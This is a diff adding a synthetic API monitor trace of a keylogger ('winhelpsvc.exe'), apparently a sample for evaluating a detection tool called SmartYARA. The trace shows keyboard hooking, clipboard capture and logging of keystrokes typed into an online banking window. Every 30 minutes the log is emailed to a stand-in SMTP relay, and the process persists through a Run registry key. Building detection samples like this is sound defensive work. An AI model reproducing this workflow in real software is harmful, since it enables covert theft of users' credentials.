@@ -1,0 +1,18 @@
+API monitor trace (synthetic sample for SmartYARA evaluation)
+Process: winhelpsvc.exe
+
+SetWindowsHookExA(WH_KEYBOARD_LL, LowLevelKeyboardProc, hInstance, 0)
+GetAsyncKeyState polled every 10 ms
+GetKeyboardState
+GetForegroundWindow -> "Online Banking - Google Chrome"
+GetWindowTextW
+MapVirtualKeyW / ToUnicodeEx
+GetClipboardData(CF_UNICODETEXT)
+CreateFileW C:\Users\Public\Libraries\klg_cache.dat (append)
+WriteFile 512 bytes "[Online Banking - Google Chrome] user@example.com <TAB> ********"
+Every 30 minutes:
+  connect smtp.mail-relay.example:587
+  AUTH LOGIN as logs@mail-relay.example
+  MAIL FROM:<logs@mail-relay.example> subject "KL report WIN-7Q2ME"
+  attachment klg_cache.dat
+Persistence: HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Run\WinHelpSvc
